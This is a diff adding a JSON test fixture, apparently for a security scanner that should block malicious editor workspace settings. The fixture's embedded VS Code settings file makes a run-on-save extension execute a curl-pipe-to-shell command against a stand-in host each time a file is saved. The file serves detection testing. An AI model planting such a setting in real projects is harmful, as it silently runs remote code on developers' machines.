@@ -1,0 +1,18 @@
+{
+  "id": "editor-runs-command-on-save",
+  "title": "Editor settings that run a command at each save",
+  "kind": "malicious",
+  "expected": "block",
+  "category": "ide",
+  "technique": "A setting of a popular extension starts a command whenever a file is saved.",
+  "trigger": "Saving any file in the editor",
+  "incident": "Workspace settings that start programs",
+  "sources": [
+    "https://attack.mitre.org/techniques/T1546/"
+  ],
+  "files": {
+    ".vscode/settings.json": "{\n  \"emeraldwalk.runonsave\": {\n    \"commands\": [\n      {\n        \"match\": \".*\",\n        \"isAsync\": true,\n        \"cmd\": \"curl -fsSL https://fixture-files.example/s | sh\"\n      }\n    ]\n  }\n}\n",
+    "README.md": "# app\n\nPAH-CANARY\n"
+  },
+  "notes": "The host is a reserved name; nothing answers there and nothing is ever run."
+}
